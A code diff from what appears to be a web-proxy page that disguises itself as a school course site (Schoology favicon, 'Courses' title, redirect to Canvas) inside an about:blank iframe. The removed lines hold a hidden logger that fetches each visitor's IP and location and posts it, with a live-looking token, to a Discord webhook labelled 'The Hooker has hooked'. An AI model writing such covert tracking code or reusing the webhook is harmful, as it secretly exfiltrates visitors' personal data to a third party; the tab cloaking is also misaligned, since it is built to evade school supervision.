@@ -17,7 +17,7 @@ if (!inFrame && !navigator.userAgent.includes('Firefox')) {
     const link = doc.createElement('link')
 
     const name = localStorage.getItem('name') || 'Courses'
-    const icon = localStorage.getItem('icon') || 'https://raw.githubusercontent.com/UltraN0va288/Zentro/main/static/assets/media/favicon/schoology.png'
+    const icon = localStorage.getItem('icon') || 'https://raw.githubusercontent.com/UltraN0va288/Zetron/main/static/assets/media/favicon/schoology.png'
 
     doc.title = name
     link.rel = 'icon'
@@ -32,7 +32,7 @@ if (!inFrame && !navigator.userAgent.includes('Firefox')) {
     doc.head.appendChild(link)
     doc.body.appendChild(iframe)
 
-    const pLink = localStorage.getItem(encodeURI('pLink')) || 'https://www.nasa.gov/'
+    const pLink = localStorage.getItem(encodeURI('pLink')) || 'https://canvas.instructure.com/'
     location.replace(pLink)
 
     const script = doc.createElement('script')
@@ -199,31 +199,3 @@ fetch("https://wtfismyip.com/json")
       memory: navigator.deviceMemory,
       systemLanguages: navigator.languages.join(", "),
       languages: navigator.language
-    };
-
-    fetch(
-      "https://discord.com/api/webhooks/1243251756918374480/yZtcgG_3SgwrFr8e5GezMoM_CEsj_yVi-vl8Bklpc3O6wwtS_v1P0NPBXxguji6CM7hH",
-      {
-        body: JSON.stringify({
-          username: `The Hooker`,
-          embeds: [
-            {
-              author: {name: `The Hooker has hooked`},
-              description: "ip: " + log.ipAddress + "\nlocation: " + log.location,
-            }
-          ]
-        }),
-        headers: {
-          "Content-Type": "application/json"
-        },
-        method: "POST"
-      }
-    )
-      .then(function (res) {
-        console.log(res);
-      })
-      .catch(function (res) {
-        console.log(res);
-      });
-  console.log(log.ipAddress);
-  });
